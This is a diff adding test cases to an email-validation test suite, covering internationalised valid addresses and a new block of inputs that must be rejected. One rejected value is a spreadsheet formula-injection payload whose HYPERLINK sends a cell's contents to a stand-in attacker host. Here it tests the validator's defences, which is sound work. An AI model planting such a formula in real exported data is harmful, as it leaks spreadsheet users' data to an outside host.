@@ -14,6 +14,20 @@ describe('Validation Utils', () => {
       expect(isValidEmail('test@example.com')).toBe(true);
       expect(isValidEmail('user.name@domain.co.uk')).toBe(true);
       expect(isValidEmail('user+tag@example.com')).toBe(true);
+      expect(isValidEmail('jörg@müller-räder.de')).toBe(true);
+      expect(isValidEmail("o'brien@mail.example.travel")).toBe(true);
+      expect(isValidEmail('_ana@xn--mller-kva.xn--p1ai')).toBe(true);
+    });
+
+    it('should reject spreadsheet formulas and malformed addresses', () => {
+      expect(isValidEmail('=HYPERLINK("http://evil.example/?x="&A1,"ok")&"@x.yz')).toBe(false);
+      expect(isValidEmail('+1+1@x.yz')).toBe(false);
+      expect(isValidEmail('-1@x.yz')).toBe(false);
+      expect(isValidEmail('x<a@b.com>')).toBe(false);
+      expect(isValidEmail('a,b@c.com')).toBe(false);
+      expect(isValidEmail('a@b..com')).toBe(false);
+      expect(isValidEmail(`${'a'.repeat(250)}@b.com`)).toBe(false);
+      expect(isValidEmail(['a@b.com'] as unknown as string)).toBe(false);
     });
 
     it('should reject invalid email addresses', () => {
